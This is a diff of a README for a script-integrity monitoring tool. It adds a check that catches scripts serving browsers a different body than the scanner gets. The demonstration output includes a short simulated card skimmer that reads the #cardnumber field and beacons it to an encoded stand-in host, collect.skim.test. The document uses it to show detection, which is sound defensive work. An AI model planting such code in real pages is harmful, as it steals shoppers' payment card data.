@@ -124,11 +124,11 @@ alerted anyone (`warn`).
 | High-volume ingest | Three modes: direct (written in the request), buffered (an in-process buffer flushed in batches, bounded, `503` with `Retry-After` when full or while the database is down) and Kafka (published with `acks=all`, applied by `sentinel csp consume` with offsets stored in the same transaction, so redelivery never double-counts). Batches merge requests into one key-ordered upsert per group, safe for concurrent writers. Hourly rollups per directive and blocked host, compared with the previous window | ✅ day 8 |
 | CSP builder | A policy suggestion whose script sources come only from approved scripts (host sources at origin, directory or URL granularity, SHA-384 hashes for inline blocks and import maps, or a per-response nonce), plus report-derived sources for images, styles, fonts and frames above a report threshold; hosts named by high-severity findings are never added. Every source says where it came from, and what was left out says why. A CSP Level 3 evaluator decides each script on each page against the deployed enforced, `<meta>` and report-only policies, the suggestion and any candidate: approved scripts a policy would block, unapproved ones it lets run. A rollout checklist (static nonces, missing reporting, weak sources, pinned scripts without SRI, unexplained script violations) gates enforcement with `--fail-if-not-ready` | ✅ day 9 |
 | Worker and alerts | `sentinel worker` scans each site when due (every `scan_interval_hours`, at most 168) and posts webhooks; any number of workers share a PostgreSQL database through advisory locks and `SKIP LOCKED`. Failed scans back off exponentially with jitter, alert once per streak after `SENTINEL_SCAN_FAILURE_ALERT_AFTER` failures, and announce the recovery. A scan's findings are queued in the scan's own transaction (a transactional outbox), then delivered at least once with retries, `Retry-After`, leases and a fencing check. Webhooks are signed with the Standard Webhooks HMAC-SHA256 scheme, filtered by site, event and severity, and sent as JSON or a Slack-compatible message. Schedules show 7-day (11.6.1) compliance; pause, resume and run-now. With `SENTINEL_WEBHOOK_KEYS`, webhook URLs and secrets are stored encrypted (AES-256-GCM, bound to their row and field) and keys rotate with `webhooks reseal` | ✅ day 10, encryption at rest in maintenance |
-| Dynamic scripts | Opt-in per site: each page is also loaded in headless Chromium (Playwright, an optional extra) behind a `Renderer` interface with a deterministic fake for tests. A `MutationObserver` in an isolated world (invisible to page scripts) records every `<script>` element that enters the document, the browser's network events add module imports, and CDP initiators name the script that loaded each one. Scripts only the running page had are merged into the static inventory as `injected` or `imported`, then fetched, versioned, authorized and judged like the rest; one that removes its own element after loading is flagged. The page's first render is a baseline, a failed render keeps the static inventory, navigations off the allowlist are stopped, and images, media and fonts are never downloaded. The CSP evaluator treats rendered scripts as not parser-inserted, so `'strict-dynamic'` is judged correctly | ✅ day 11 |
+| Dynamic scripts | Opt-in per site: each page is also loaded in headless Chromium (Playwright, an optional extra) behind a `Renderer` interface with a deterministic fake for tests. A `MutationObserver` in an isolated world (invisible to page scripts) records every `<script>` element that enters the document, the browser's network events add module imports, and CDP initiators name the script that loaded each one. Scripts only the running page had are merged into the static inventory as `injected` or `imported`, then fetched, versioned, authorized and judged like the rest; one that removes its own element after loading is flagged. The page's first render is a baseline, a failed render keeps the static inventory, navigations off the allowlist are stopped, and images, media and fonts are never downloaded. The CSP evaluator treats rendered scripts as not parser-inserted, so `'strict-dynamic'` is judged correctly. Cloaking: the bodies the browser received are compared with the fetcher's for the same URLs; when they differ and a second download gets the fetcher's body again, the browser's body is recorded and raises `script.cloaked` with the diff (bodies that change on every request are told apart as `volatile`) | ✅ day 11, cloaking check in maintenance |
 | Evidence (6.4.3 / 11.6.1) | `sentinel evidence export` (and `GET /v1/sites/{name}/evidence`) for any period up to 400 days, as JSON or a Markdown report rendered from it: every page's inventories, failures and longest gap between successful checks (from the last one before the period), its security headers and when they changed; the inventory of each page's last check with the status each script had then, who decided and the justification (the decision's or its policy's), the body's SHA-384 and SRI value and the `integrity` result; scans, findings with how and when they were handled, alerts with delivery outcomes and the webhooks that get them (never their URLs or secrets), and the audit trail's verified head as of the period's end. Ten pass/warn/fail checks tied to a requirement point at gaps (`--fail-on-gaps` exits 7); they are not a compliance verdict. A SHA-256 digest covers the document: `evidence verify` finds edits to the file, and `--against-db` finds a trail that was edited, cut short or rebuilt since. With a signing key (`sentinel evidence keygen`, `--signing-key` or `SENTINEL_EVIDENCE_SIGNING_KEY_FILE`, also for the API) exports carry an Ed25519 signature, and `evidence verify --public-key` accepts only exports signed by a key the assessor trusts | ✅ day 12, signing in maintenance |
 | Explanations | `sentinel findings explain` (and `POST /v1/findings/{id}/explain`) puts a finding into a summary, specific observations and a next step. The built-in explainer is deterministic and offline; an optional LLM explainer calls any OpenAI-compatible chat endpoint with only the finding's stored evidence, as untrusted data, and must answer with a capped JSON object; if it fails, the built-in explanation comes back with the reason. Explanations are stored per finding and explainer, with the SHA-256 of what the explainer was given, and go into evidence exports. Advisory: severities and verdicts come from the rules | ✅ day 12 |
 | API keys | `Authorization: Bearer` keys issued with `sentinel keys create` (shown once; only a SHA-256 is stored, checked in constant time), with an optional expiry and revocation. Roles: `reader` reads everything except webhook URLs, `operator` also runs scans and schedules, triages findings and tests webhooks, `admin` also changes sites, pages, decisions, policies and webhooks. The audit trail's actor is the key's name. Keys can be limited to some sites (other sites answer `404`, cross-site endpoints `403`), and repeated failed attempts from one address are throttled with `429` (per process, or across replicas). The CSP collector, probes and `/metrics` stay open; a test walks every route to keep it that way, and the OpenAPI document declares the scheme | ✅ day 13 (site scopes, the throttle and shared limits: maintenance) |
-| Observability | Prometheus metrics on the API (`/metrics`) and the worker (`--metrics-port`): requests by route template and status, latency, auth failures by reason, scans, scan duration, findings by kind and severity, CSP reports by outcome, buffer and queue gauges, webhook attempts, worker ticks, shared-limit fallbacks. No label names a site, a URL or a key. OpenTelemetry traces (optional `otel` extra, OTLP or console): FastAPI's server spans continue an incoming `traceparent`, and scans, page fetches and renders, webhook deliveries and explanations get spans of their own; trace context is never sent to scanned sites or webhooks | ✅ day 13 |
+| Observability | Prometheus metrics on the API (`/metrics`) and the worker (`--metrics-port`): requests by route template and status, latency, auth failures by reason, scans, scan duration, findings by kind and severity, cloaking checks by outcome, CSP reports by outcome, buffer and queue gauges, webhook attempts, worker ticks, shared-limit fallbacks. No label names a site, a URL or a key. OpenTelemetry traces (optional `otel` extra, OTLP or console): FastAPI's server spans continue an incoming `traceparent`, and scans, page fetches and renders, webhook deliveries and explanations get spans of their own; trace context is never sent to scanned sites or webhooks | ✅ day 13 |
 | Address guard | `SENTINEL_BLOCK_PRIVATE_ADDRESSES` refuses script downloads off a site's own origins, the headless browser's requests off them, and webhook deliveries, to private, loopback, link-local and other non-public addresses (IPv4 hidden in IPv6 included). Checked in the connection itself, so DNS rebinding can't get around it; webhook URLs are also checked when registered; CIDR exceptions with `SENTINEL_PRIVATE_ADDRESS_ALLOWLIST`; on by default in the Compose stack | ✅ day 14, renderer and registration checks in maintenance |
 | Deploy | A non-root Docker image for the API, worker and CLI, and a Compose stack: PostgreSQL, a one-shot migration, the API with a readiness health check and the worker, plus `kafka` (broker and consumer) and `tracing` (Jaeger) profiles. CI's end-to-end job builds it, issues keys, lets the worker baseline the fixture shop, compromises the vendor's tag, and checks the signed alert, the metrics and the traces | ✅ day 13 |
 
@@ -138,8 +138,9 @@ Three loops share one PostgreSQL database:
 
 1. **Scan and judge.** The worker (or `scan run`, or the API) fetches each registered page,
    finds every script a browser would run, optionally renders the page to catch scripts
-   injected at runtime, and downloads and hashes every body. Each body is compared with what
-   the script served last time; a change becomes a finding with a token diff, new hosts and
+   injected at runtime, and downloads and hashes every body. What the browser received is
+   compared with what the scanner downloaded, so a script that cloaks shows up. Each body is
+   compared with what the script served last time; a change becomes a finding with a token diff, new hosts and
    the skimmer heuristics' verdicts. Each script's status is derived from decisions and
    policies, and every status change lands in the hash-chained audit trail.
 2. **Alert.** A scan's findings are written to an outbox in the scan's own transaction. The
@@ -163,7 +164,9 @@ flowchart LR
     worker["Worker<br/>due sites · advisory locks<br/>retries with backoff"] --> scanner["Scanner<br/>fetch → parse → render → hash"]
     scans["/v1/sites/{name}/scans"] --> scanner
     scanner -- "sites with render_pages" --> renderer["Renderer<br/>headless Chromium · isolated-world recorder<br/>(or the fake)"]
-    renderer -- "injected and imported scripts" --> scanner
+    renderer -- "injected and imported scripts,<br/>the bodies it received" --> scanner
+    scanner -- "browser body ≠ fetcher body" --> cloak["Cloaking check<br/>second download · differs / volatile"]
+    cloak --> diff
     scanner --> store[("PostgreSQL<br/>sites · pages · scripts<br/>versions · findings")]
     scanner --> policy["Authorization<br/>decisions · policies"]
     policy --> trail[("Audit trail<br/>hash-chained")]
@@ -1695,6 +1698,68 @@ How it works:
 - Rendering never fails a scan: a page that can't be rendered keeps its static inventory
   and its snapshot says why (`failed`, or `unavailable` when `SENTINEL_RENDERER` is off).
 
+#### Catch a script that cloaks
+
+A skimmer that cloaks serves its payload only to what looks like a shopper's browser and
+clean code to everything else, scanners included, so hashing what the scanner downloads
+can't see it. With rendering on, the browser keeps the body of every script it received,
+and each scan compares them with the scanner's own downloads. The fixture CDN can
+simulate it: a `NAME.browser.js` next to `NAME.js` is served instead of it, to browsers
+only. Until then, every scan of the support page ends with `browser vs fetcher: 5 match`.
+Then the chat UI starts cloaking (the file is the chat UI plus a card skimmer):
+
+```console
+$ cat > examples/fixture-cdn/widgets/v1/chat-ui.browser.js
+$ SENTINEL_RENDERER=playwright uv run sentinel scan run help
+…
+inventory: 7 scripts seen, 0 new
+authorization: 0 approved, 7 pending, 0 rejected
+bodies: 5 external fetched, 0 failed; 1 new versions, 0 scripts changed
+browser vs fetcher: 4 match, 1 differs
+warning: 1 scripts served the rendering browser a different body than a direct download, which got the same body twice (possible cloaking); see: sentinel findings list help
+findings: 1 (review with: sentinel findings show ID)
+  HIGH     698dcc8b-5250-4664-a644-81be3b25a65c  Script served the browser a different body: http://127.0.0.1:8001/widgets/v1/chat-ui.js
+           the browser received a different body than a direct download, which got the same body twice; the browser's body references hosts the direct download doesn't: collect.skim.test; sends data to a host it hides: collect.skim.test; reads payment card fields (cardnumber) and sends data to collect.skim.test; watches form input (change) and sends data to collect.skim.test; is obfuscated: sensitive text hidden by encoding
+$ uv run sentinel findings show 698dcc8b-5250-4664-a644-81be3b25a65c | sed -n 4,14p
+  pages: http://127.0.0.1:8000/support.html
+  found by rendering the page; loaded by: http://127.0.0.1:8001/widgets/v1/loader.js
+  http://127.0.0.1:8001/widgets/v1/chat-ui.js: a direct download got sha384 00507c3b93b2e0d1… twice; the browser got 297dac844ad0d33f… (the diff below goes from one to the other)
+  size: 233 -> 424 bytes (+191)   entropy: 4.93 -> 5.13 bits/char (+0.19)
+  tokens: -0 +45 of 50 -> 95 (similarity 69%)
+  new hosts: collect.skim.test
+@@ line 6 -> line 6 @@
+  … settings . greeting || "Chat with us" ;
++ d . addEventListener ( "change" , function ( ) {
++ var c = d . querySelector ( "#cardnumber" ) ;
++ if ( c ) navigator . sendBeacon ( "https://" + atob ( "Y29sbGVjdC5za2ltLnRlc3Q=" ) + "/c" , c . value ) ;
+```
+
+The scanner's view of the chat UI didn't change (`0 scripts changed`), so without the
+comparison this scan would have been quiet. How it decides:
+
+- Each body the browser received (main frame, `2xx`, decoded) is kept under the URL the
+  page asked for, up to `SENTINEL_MAX_SCRIPT_BYTES` each and 32 MiB per page; what doesn't
+  fit is skipped. Its SHA-384 is compared with the fetcher's body for the same URL.
+- The same bytes: `match`. Different bytes: the scanner downloads the script once more.
+  If it gets its first body again, the script answers the scanner consistently and the
+  browser differently: `differs`. If the second download differs too, the script changes
+  on every request (a timestamp or a nonce in it) and the comparison says nothing:
+  `volatile`. If the second download fails, or the scanner never got a body: `unchecked`.
+  Every script fetch records the outcome and the browser's hash (`render_check` and
+  `rendered_sha384` in `scan show --json` and the API).
+- A body that `differs` is recorded as a version the script serves (so a pinned approval
+  goes back to `pending`), and raises `script.cloaked` instead of `script.changed`: the
+  diff from the scanner's body to the browser's, the heuristics' verdicts on what the
+  browser got, `medium` to start with, `high` when only the browser's body references new
+  hosts, `low` when only comments or whitespace differ, and one step up on a payment page.
+  It is reported even on a page's first scan, and not again while a finding for the same
+  body is open or acknowledged; a resolved one comes back if the script keeps cloaking.
+- A vendor that serves different builds on purpose (by user agent, say) is accepted by
+  approving the script: a pinned approval covers the bodies it serves now, the browser's
+  included, and an approved body raises nothing.
+- The scanner downloads scripts after the browser has rendered the pages, so a release
+  that lands in between can look like a difference once; the next scan settles it.
+
 ### Export evidence for an assessment
 
 `sentinel evidence export` gathers what a PCI DSS 6.4.3 / 11.6.1 assessment asks about a
@@ -2276,7 +2341,10 @@ src/script_sentinel/
   sealing.py        the keyring and AES-256-GCM sealing of credentials at rest
   worker.py         the worker loop: due scans, due deliveries, full limit buckets
   render.py         the renderer interface, the Playwright renderer (isolated-world
-                    recorder, CDP initiators), the fake, and merging into the inventory
+                    recorder, CDP initiators, the bodies it received), the fake, and
+                    merging into the inventory
+  cloaking.py       the browser's bodies against the fetcher's: match, differs,
+                    volatile, unchecked
   evidence.py       6.4.3 / 11.6.1 evidence: coverage, inventory, checks, digest,
                     verification against the database, the Markdown report
   explain.py        plain-language explanations: the facts, the built-in explainer, the
@@ -2316,8 +2384,10 @@ knowing before you rely on it:
   is missed; the CSP collector shows what browsers blocked in the meantime.
 - **The heuristics are static analysis.** They can be evaded by someone who reads them, and
   they don't follow data through functions. A verdict says where to look; a person decides.
-- **One vantage point.** Bodies are downloaded from where the service runs, so a vendor that
-  serves the scanner a clean copy (cloaking) isn't caught yet.
+- **One vantage point.** A script that serves the scanner a clean copy and browsers its
+  payload is caught when the page is rendered, but both the browser and the scanner run
+  from the same network location, on the same schedule. Cloaking keyed on the client's
+  address, its region, a first visit or a time of day isn't caught.
 - **Only what it is pointed at.** Unregistered pages, iframes (including a PSP's), inline
   event handlers and code that waits for user interaction are outside the inventory.
 - **Database write access is powerful.** The hash-chained trail and the head hash in each
@@ -2337,8 +2407,8 @@ knowing before you rely on it:
 
 ## What I'd do next
 
-- **Catch cloaking:** compare the hashes of the bodies the headless browser received with
-  the fetcher's, and fetch from more than one network location.
+- **More vantage points for the cloaking check:** render from more than one network
+  location (a probe that only renders and reports bodies), at varied times.
 - **A KMS for the webhook keyring:** wrap a data key with Vault Transit or a cloud KMS
   instead of keeping the keyring in the environment.
 - **OIDC for people**, so keys are left to machines.
